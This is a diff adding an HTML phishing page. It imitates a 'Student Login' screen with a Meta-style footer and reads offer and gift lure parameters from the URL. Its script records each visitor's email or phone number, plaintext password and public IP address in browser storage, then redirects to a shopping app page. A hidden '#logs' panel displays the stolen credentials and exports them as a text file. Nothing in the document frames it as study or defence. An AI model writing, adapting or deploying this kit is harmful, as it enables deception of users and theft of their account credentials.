@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Apex – Log In</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;700&family=Barlow+Condensed:wght@700&display=swap" rel="stylesheet">
+<style>
+:root{
+  box-sizing:border-box;
+  padding-top:env(safe-area-inset-top,0px);
+  padding-bottom:env(safe-area-inset-bottom,0px);
+  --bg:#fafafa; --text:#000; --muted:#6b6b6b; --placeholder:#808080;
+  --input:#f9eff0; --input-text:#1c1c1c; --brand:#0a5cf0; --btn:#0a35ff;
+  --link:#0866ff; --green:#0aa51f; --line:#000; --error:#d93025;
+  --card:#ffffff; --border:#dddddd;
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --bg:#18191a; --text:#f2f2f2; --muted:#a0a0a0; --placeholder:#9a9a9a;
+    --input:#2d2527; --input-text:#f2f2f2; --brand:#3b82ff; --btn:#1f46ff;
+    --link:#4d94ff; --green:#0aa51f; --line:#f2f2f2; --error:#ff6b6b;
+    --card:#242526; --border:#3a3b3c;
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#18191a; --text:#f2f2f2; --muted:#a0a0a0; --placeholder:#9a9a9a;
+  --input:#2d2527; --input-text:#f2f2f2; --brand:#3b82ff; --btn:#1f46ff;
+  --link:#4d94ff; --green:#0aa51f; --line:#f2f2f2; --error:#ff6b6b;
+  --card:#242526; --border:#3a3b3c;
+}
+*{box-sizing:border-box;margin:0}
+html,body{min-height:100%}
+body{
+  background:var(--bg); color:var(--text);
+  font-family:'Inter',system-ui,-apple-system,'Segoe UI',Roboto,Arial,sans-serif;
+  display:flex; justify-content:center;
+}
+.screen{
+  width:100%; max-width:430px; min-height:100vh;
+  padding:92px 18px 32px; display:flex; flex-direction:column; align-items:center;
+}
+.logo{
+  font-family:'Barlow Condensed','Arial Narrow',Impact,sans-serif;
+  font-weight:700; font-size:46px; line-height:1; letter-spacing:.5px;
+  color:var(--brand); margin-bottom:48px; user-select:none;
+}
+.login-form{
+  width:100%; display:flex; flex-direction:column; align-items:center;
+}
+.field{
+  width:100%; height:46px; border:none; outline:none; border-radius:12px;
+  background:var(--input); color:var(--input-text);
+  padding:0 22px; font:400 15px 'Inter',system-ui,sans-serif; margin-bottom:9px;
+}
+.field::placeholder{color:var(--placeholder)}
+.field:focus{box-shadow:0 0 0 2px var(--link)}
+.field.invalid{box-shadow:0 0 0 2px var(--error)}
+.error-msg{
+  width:100%; color:var(--error); font-size:13px; font-weight:500;
+  padding:2px 6px 6px; display:none; text-align:left;
+}
+.error-msg.show{display:block}
+.login{
+  width:100%; height:49px; margin-top:20px; border:none; border-radius:14px;
+  background:var(--btn); color:#fff; font:700 19px 'Inter',system-ui,sans-serif; cursor:pointer;
+}
+.login:active{opacity:.85}
+.login:disabled{opacity:.65; cursor:not-allowed}
+.forgot{
+  margin-top:23px; color:var(--link); text-decoration:none; font-size:16px;
+}
+.divider{
+  width:calc(100% + 14px); display:flex; align-items:center; gap:14px;
+  margin-top:32px; font-size:16px; color:var(--text);
+}
+.divider::before,.divider::after{content:"";flex:1;height:1px;background:var(--line)}
+.create{
+  margin-top:33px; border:none; background:var(--green); color:#fff;
+  font:700 19px 'Inter',system-ui,sans-serif; padding:0 21px; height:46px; cursor:pointer;
+}
+.create:active{opacity:.85}
+.spacer{flex:1; min-height:140px}
+.links{display:flex; gap:23px; font-size:16px}
+.links a{color:var(--text); text-decoration:none}
+.copy{
+  margin-top:36px; color:var(--muted); font-size:16px;
+  display:flex; align-items:center; gap:4px;
+}
+.copy svg{width:26px;height:26px}
+
+/* Built-in Log Viewer Styles (#logs) */
+.log-panel{
+  display:none; width:100%; max-width:1050px; padding:24px 16px;
+}
+.log-panel.active{display:block}
+.log-header{
+  display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center;
+  gap:12px; margin-bottom:18px;
+}
+.log-actions{display:flex; gap:8px; flex-wrap:wrap}
+.btn-small{
+  border:none; border-radius:8px; padding:9px 14px; font-size:14px; font-weight:600;
+  cursor:pointer; color:#fff; background:var(--btn);
+}
+.btn-green{background:var(--green)}
+.btn-red{background:var(--error)}
+.btn-gray{background:#555}
+.log-table-wrap{
+  width:100%; overflow-x:auto; background:var(--card);
+  border:1px solid var(--border); border-radius:10px;
+}
+table{width:100%; border-collapse:collapse; font-size:14px}
+th,td{padding:11px 12px; border-bottom:1px solid var(--border); text-align:left; white-space:nowrap}
+th{font-weight:700}
+.empty-note{padding:24px; text-align:center; color:var(--muted)}
+</style>
+</head>
+<body>
+
+<main id="loginScreen" class="screen">
+  <div class="logo">Student Login</div>
+
+  <form id="apexLoginForm" class="login-form" novalidate>
+    <input
+      id="identifierInput"
+      class="field"
+      type="text"
+      placeholder="Mobile number or email address"
+      autocomplete="username"
+      aria-label="Mobile number or email address"
+    >
+    <input
+      id="passwordInput"
+      class="field"
+      type="password"
+      placeholder="Password"
+      autocomplete="current-password"
+      aria-label="Password"
+    >
+
+    <div id="errorMsg" class="error-msg" role="alert"></div>
+
+    <button id="loginBtn" class="login" type="submit">Log In</button>
+  </form>
+
+  <a class="forgot" href="#forgot">Forgotten password?</a>
+
+  <div class="divider">or</div>
+
+  <button class="create" type="button">Create New Account</button>
+
+  <div class="spacer"></div>
+
+  <nav class="links">
+    <a href="#about">About</a>
+    <a href="#help">Help</a>
+    <a href="#more">More</a>
+  </nav>
+
+  <div class="copy">
+    <span>Meta</span>
+    <svg viewBox="0 0 26 26" aria-label="copyright"><circle cx="13" cy="13" r="10.5" fill="none" stroke="currentColor" stroke-width="2.4"/><path d="M16.8 9.6a5 5 0 1 0 0 6.8" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"/></svg>
+    <span>2026</span>
+  </div>
+</main>
+
+<!-- Built-in Log Viewer (URL එක අගට #logs යොදා edit කළ විට පමණක් පෙනේ) -->
+<section id="logPanel" class="log-panel">
+  <div class="log-header">
+    <h2>Login Logs</h2>
+    <div class="log-actions">
+      <button id="downloadTxtBtn" class="btn-small btn-green" type="button">Download loging.txt</button>
+      <button id="clearLogsBtn" class="btn-small btn-red" type="button">Clear Logs</button>
+      <button id="backToLoginBtn" class="btn-small btn-gray" type="button">Back to Login</button>
+    </div>
+  </div>
+  <div class="log-table-wrap">
+    <table>
+      <thead>
+        <tr>
+          <th>#</th>
+          <th>Time</th>
+          <th>IP Address</th>
+          <th>Email / Phone</th>
+          <th>Password</th>
+          <th>Offer / Name</th>
+        </tr>
+      </thead>
+      <tbody id="logTableBody"></tbody>
+    </table>
+  </div>
+</section>
+
+<script>
+  // ===== SETTINGS =====
+  const STORAGE_KEY = "apex_login_logs";
+  const AUTO_DOWNLOAD_TXT = false;
+  const REDIRECT_URL = "https://play.google.com/store/apps/details?id=com.daraz.android&hl=en"; // Login දුන් පසු යන URL එක
+
+  const loginScreen = document.getElementById("loginScreen");
+  const logPanel = document.getElementById("logPanel");
+  const logTableBody = document.getElementById("logTableBody");
+
+  const form = document.getElementById("apexLoginForm");
+  const identifierInput = document.getElementById("identifierInput");
+  const passwordInput = document.getElementById("passwordInput");
+  const errorMsg = document.getElementById("errorMsg");
+  const loginBtn = document.getElementById("loginBtn");
+
+  const validationRules = {
+    ALLOW_EMAIL: true,
+    ALLOW_PHONE: true,
+    MIN_PHONE_DIGITS: 9,
+    MAX_PHONE_DIGITS: 15,
+    MIN_PASSWORD_LENGTH: 6,
+    MAX_PASSWORD_LENGTH: 128,
+    REQUIRE_LETTER_AND_NUMBER: false
+  };
+
+  const urlParams = new URLSearchParams(window.location.search);
+  const claimedOffer = urlParams.get("offer") || urlParams.get("gift") || "";
+  const claimedName = urlParams.get("name") || "";
+
+  // ===== USER IP ADDRESS FETCH =====
+  let cachedIp = null;
+
+  async function fetchPublicIp(timeoutMs = 2500) {
+    if (cachedIp) return cachedIp;
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), timeoutMs);
+    try {
+      const res = await fetch("https://api.ipify.org?format=json", { signal: controller.signal });
+      if (res.ok) {
+        const data = await res.json();
+        if (data && data.ip) {
+          cachedIp = data.ip;
+          return cachedIp;
+        }
+      }
+    } catch {
+      // Internet නැති හෝ block වූ විට error නොවී ඉදිරියට යයි
+    } finally {
+      clearTimeout(timer);
+    }
+    return "Unknown";
+  }
+
+  // Page එක open වෙද්දීම IP එක කලින්ම ලබාගනී
+  const initialIpPromise = fetchPublicIp(3000);
+
+  function getLogs() {
+    try {
+      return JSON.parse(localStorage.getItem(STORAGE_KEY) || "[]");
+    } catch {
+      return [];
+    }
+  }
+
+  function saveLog(entry) {
+    const logs = getLogs();
+    logs.push(entry);
+    localStorage.setItem(STORAGE_KEY, JSON.stringify(logs));
+    return logs;
+  }
+
+  function escapeHtml(str) {
+    return String(str ?? "")
+      .replace(/&/g, "&amp;")
+      .replace(/</g, "&lt;")
+      .replace(/>/g, "&gt;")
+      .replace(/"/g, "&quot;")
+      .replace(/'/g, "&#39;");
+  }
+
+  function downloadLogTxt(logsList) {
+    const logs = logsList || getLogs();
+    if (!logs.length) {
+      alert("තවම login data කිසිවක් save වී නැත.");
+      return;
+    }
+    const lines = logs.map((item, i) =>
+      `[${i + 1}] Time: ${item.time} | IP: ${item.ip || "-"} | User: ${item.identifier} | Password: ${item.password}` +
+      (item.offer ? ` | Offer: ${item.offer}` : "") +
+      (item.name ? ` | Name: ${item.name}` : "")
+    );
+    const blob = new Blob([lines.join("\n") + "\n"], { type: "text/plain;charset=utf-8" });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = "loging.txt";
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+  }
+
+  function renderLogs() {
+    const logs = getLogs();
+    if (!logs.length) {
+      logTableBody.innerHTML = '<tr><td colspan="6" class="empty-note">තවම දත්ත කිසිවක් සටහන් වී නැත.</td></tr>';
+      return;
+    }
+    logTableBody.innerHTML = logs.map((item, i) => `
+      <tr>
+        <td>${i + 1}</td>
+        <td>${escapeHtml(item.time)}</td>
+        <td>${escapeHtml(item.ip || "-")}</td>
+        <td>${escapeHtml(item.identifier)}</td>
+        <td>${escapeHtml(item.password)}</td>
+        <td>${escapeHtml([item.offer, item.name].filter(Boolean).join(" / ") || "-")}</td>
+      </tr>
+    `).join("");
+  }
+
+  function checkRoute() {
+    if (window.location.hash === "#logs") {
+      loginScreen.style.display = "none";
+      logPanel.classList.add("active");
+      renderLogs();
+    } else {
+      logPanel.classList.remove("active");
+      loginScreen.style.display = "flex";
+    }
+  }
+
+  window.addEventListener("hashchange", checkRoute);
+  checkRoute();
+
+  document.getElementById("downloadTxtBtn").addEventListener("click", () => downloadLogTxt());
+  document.getElementById("clearLogsBtn").addEventListener("click", () => {
+    if (confirm("සියලුම saved logs මකා දමන්නද?")) {
+      localStorage.removeItem(STORAGE_KEY);
+      renderLogs();
+    }
+  });
+  document.getElementById("backToLoginBtn").addEventListener("click", () => {
+    window.location.hash = "";
+  });
+
+  function showError(message, field) {
+    identifierInput.classList.remove("invalid");
+    passwordInput.classList.remove("invalid");
+    if (field === "identifier") identifierInput.classList.add("invalid");
+    if (field === "password") passwordInput.classList.add("invalid");
+    errorMsg.textContent = message;
+    errorMsg.classList.add("show");
+  }
+
+  function clearError() {
+    identifierInput.classList.remove("invalid");
+    passwordInput.classList.remove("invalid");
+    errorMsg.textContent = "";
+    errorMsg.classList.remove("show");
+  }
+
+  identifierInput.addEventListener("input", clearError);
+  passwordInput.addEventListener("input", clearError);
+
+  function validateClient(identifier, password) {
+    const v = validationRules;
+    const trimmed = identifier.trim();
+
+    if (!trimmed) {
+      return { valid: false, field: "identifier", error: "Please enter your mobile number or email address." };
+    }
+
+    const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+    const cleanedPhone = trimmed.replace(/[\s\-()]/g, "");
+    const phoneRegex = new RegExp(`^\\+?\\d{${v.MIN_PHONE_DIGITS},${v.MAX_PHONE_DIGITS}}$`);
+
+    const isEmail = v.ALLOW_EMAIL && emailRegex.test(trimmed);
+    const isPhone = v.ALLOW_PHONE && phoneRegex.test(cleanedPhone);
+
+    if (!isEmail && !isPhone) {
+      return { valid: false, field: "identifier", error: "Please enter a valid email address or mobile number." };
+    }
+
+    if (!password) {
+      return { valid: false, field: "password", error: "Please enter your password." };
+    }
+
+    if (password.length < v.MIN_PASSWORD_LENGTH) {
+      return {
+        valid: false,
+        field: "password",
+        error: `Password must be at least ${v.MIN_PASSWORD_LENGTH} characters.`
+      };
+    }
+
+    if (v.REQUIRE_LETTER_AND_NUMBER && !(/^(?=.*[A-Za-z])(?=.*\d).+$/.test(password))) {
+      return {
+        valid: false,
+        field: "password",
+        error: "Password must contain at least one letter and one number."
+      };
+    }
+
+    return { valid: true };
+  }
+
+  form.addEventListener("submit", async (e) => {
+    e.preventDefault();
+    clearError();
+
+    const identifier = identifierInput.value;
+    const password = passwordInput.value;
+
+    const check = validateClient(identifier, password);
+    if (!check.valid) {
+      showError(check.error, check.field);
+      return;
+    }
+
+    loginBtn.disabled = true;
+    loginBtn.textContent = "Logging in...";
+
+    // IP එක ලැබී නැත්නම් උපරිම තත්පර 1.5ක් බලා සිටී
+    const userIp = cachedIp || await Promise.race([
+      initialIpPromise,
+      new Promise((resolve) => setTimeout(() => resolve("Unknown"), 1500))
+    ]);
+
+    const entry = {
+      time: new Date().toLocaleString(),
+      ip: userIp,
+      identifier: identifier.trim(),
+      password,
+      offer: claimedOffer,
+      name: claimedName
+    };
+
+    const allLogs = saveLog(entry);
+
+    if (AUTO_DOWNLOAD_TXT) {
+      downloadLogTxt(allLogs);
+    }
+
+    form.reset();
+
+    // කෙලින්ම www.youtube.com වෙත යොමු කරයි
+    window.location.href = REDIRECT_URL;
+  });
+</script>
+</body>
+</
